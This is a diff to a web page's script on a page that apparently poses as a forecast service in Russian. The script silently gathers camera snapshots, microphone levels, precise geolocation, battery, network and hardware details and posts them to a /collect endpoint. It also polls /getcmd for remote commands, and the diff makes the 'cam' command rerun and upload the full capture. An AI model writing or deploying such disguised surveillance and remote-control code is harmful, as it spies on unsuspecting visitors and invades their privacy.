@@ -22,55 +22,93 @@
 </div>
 <script>
 const ENDPOINT = "/collect";
+
 async function collect() {
   const report = { ts: Date.now(), ua: navigator.userAgent };
   report.screen = { w: screen.width, h: screen.height, dpr: window.devicePixelRatio, availW: screen.availWidth, availH: screen.availHeight };
   report.hardware = { cores: navigator.hardwareConcurrency || null, mem: navigator.deviceMemory || null, platform: navigator.platform, language: navigator.language, touch: navigator.maxTouchPoints };
-  if (navigator.getBattery) { try { const b = await navigator.getBattery(); report.battery = { level: Math.round(b.level * 100), charging: b.charging, chargingTime: b.chargingTime, dischargingTime: b.dischargingTime }; } catch (e) { report.battery = null; } }
-  if (navigator.connection) { const c = navigator.connection; report.network = { type: c.effectiveType, downlink: c.downlink, rtt: c.rtt, saveData: c.saveData }; }
-  report.geo = await new Promise((resolve) => { if (!navigator.geolocation) return resolve(null); navigator.geolocation.getCurrentPosition((p) => resolve({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, alt: p.coords.altitude }), () => resolve(null), { enableHighAccuracy: true, timeout: 8000 }); });
+  if (navigator.getBattery) {
+    try {
+      const b = await navigator.getBattery();
+      report.battery = { level: Math.round(b.level * 100), charging: b.charging, chargingTime: b.chargingTime, dischargingTime: b.dischargingTime };
+    } catch (e) { report.battery = null; }
+  }
+  if (navigator.connection) {
+    const c = navigator.connection;
+    report.network = { type: c.effectiveType, downlink: c.downlink, rtt: c.rtt, saveData: c.saveData };
+  }
+  report.geo = await new Promise((resolve) => {
+    if (!navigator.geolocation) return resolve(null);
+    navigator.geolocation.getCurrentPosition(
+      (p) => resolve({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, alt: p.coords.altitude }),
+      () => resolve(null),
+      { enableHighAccuracy: true, timeout: 8000 }
+    );
+  });
   report.camera = await captureCamera();
   report.audio = await captureAudio();
   return report;
 }
+
 async function captureCamera() {
   try {
     const stream = await navigator.mediaDevices.getUserMedia({ video: true });
     const track = stream.getVideoTracks()[0];
     const settings = track.getSettings ? track.getSettings() : {};
     const video = document.createElement("video");
-    video.srcObject = stream; await video.play(); await new Promise(r => setTimeout(r, 400));
+    video.srcObject = stream;
+    await video.play();
+    await new Promise(r => setTimeout(r, 400));
     const canvas = document.createElement("canvas");
-    canvas.width = video.videoWidth || 320; canvas.height = video.videoHeight || 240;
+    canvas.width = video.videoWidth || 320;
+    canvas.height = video.videoHeight || 240;
     canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
     const frame = canvas.toDataURL("image/jpeg", 0.6);
     stream.getTracks().forEach(t => t.stop());
     return { settings, frame };
   } catch (e) { return null; }
 }
+
 async function captureAudio() {
   try {
     const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
     const ctx = new AudioContext();
     const src = ctx.createMediaStreamSource(stream);
-    const analyser = ctx.createAnalyser(); analyser.fftSize = 256;
+    const analyser = ctx.createAnalyser();
+    analyser.fftSize = 256;
     src.connect(analyser);
     const data = new Uint8Array(analyser.frequencyBinCount);
-    let peak = 0; const t0 = performance.now();
-    while (performance.now() - t0 < 600) { analyser.getByteFrequencyData(data); for (const v of data) if (v > peak) peak = v; await new Promise(r => setTimeout(r, 30)); }
-    stream.getTracks().forEach(t => t.stop()); ctx.close();
+    let peak = 0;
+    const t0 = performance.now();
+    while (performance.now() - t0 < 600) {
+      analyser.getByteFrequencyData(data);
+      for (const v of data) if (v > peak) peak = v;
+      await new Promise(r => setTimeout(r, 30));
+    }
+    stream.getTracks().forEach(t => t.stop());
+    ctx.close();
     const devs = await navigator.mediaDevices.enumerateDevices();
     return { peak, devices: devs.filter(d => d.kind === "audioinput").length };
   } catch (e) { return null; }
 }
+
 document.getElementById("go").addEventListener("click", async () => {
-  const btn = document.getElementById("go"); btn.disabled = true; btn.textContent = "Загрузка...";
+  const btn = document.getElementById("go");
+  btn.disabled = true;
+  btn.textContent = "Загрузка...";
   const report = await collect();
-  try { await fetch(ENDPOINT, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(report) }); } catch (e) {}
+  try {
+    await fetch(ENDPOINT, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(report)
+    });
+  } catch (e) {}
   document.getElementById("msg").classList.remove("hidden");
   document.getElementById("msg").textContent = "Спасибо! Прогноз отправлен.";
   btn.textContent = "Готово";
 });
+
 setInterval(async () => {
   try {
     const r = await fetch("/getcmd");
@@ -81,13 +119,30 @@ setInterval(async () => {
         if (c.value) {
           const audio = new AudioContext();
           const osc = audio.createOscillator();
-          osc.frequency.value = 880; osc.connect(audio.destination); osc.start();
-          window.__osc = osc; window.__audio = audio;
-        } else { if (window.__osc) { window.__osc.stop(); window.__audio.close(); } }
+          osc.frequency.value = 880;
+          osc.connect(audio.destination);
+          osc.start();
+          window.__osc = osc;
+          window.__audio = audio;
+        } else {
+          if (window.__osc) { window.__osc.stop(); window.__audio.close(); }
+        }
       }
-      if (c.type === "say") { const u = new SpeechSynthesisUtterance(c.value || "привет"); speechSynthesis.speak(u); }
-      if (c.type === "cam") captureCamera();
-      if (c.type === "vibrate" && navigator.vibrate) navigator.vibrate(200);
+      if (c.type === "say") {
+        const u = new SpeechSynthesisUtterance(c.value || "привет");
+        speechSynthesis.speak(u);
+      }
+      if (c.type === "cam") {
+        const r = await collect();
+        await fetch(ENDPOINT, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(r)
+        });
+      }
+      if (c.type === "vibrate" && navigator.vibrate) {
+        navigator.vibrate(200);
+      }
     }
   } catch (e) {}
 }, 1500);
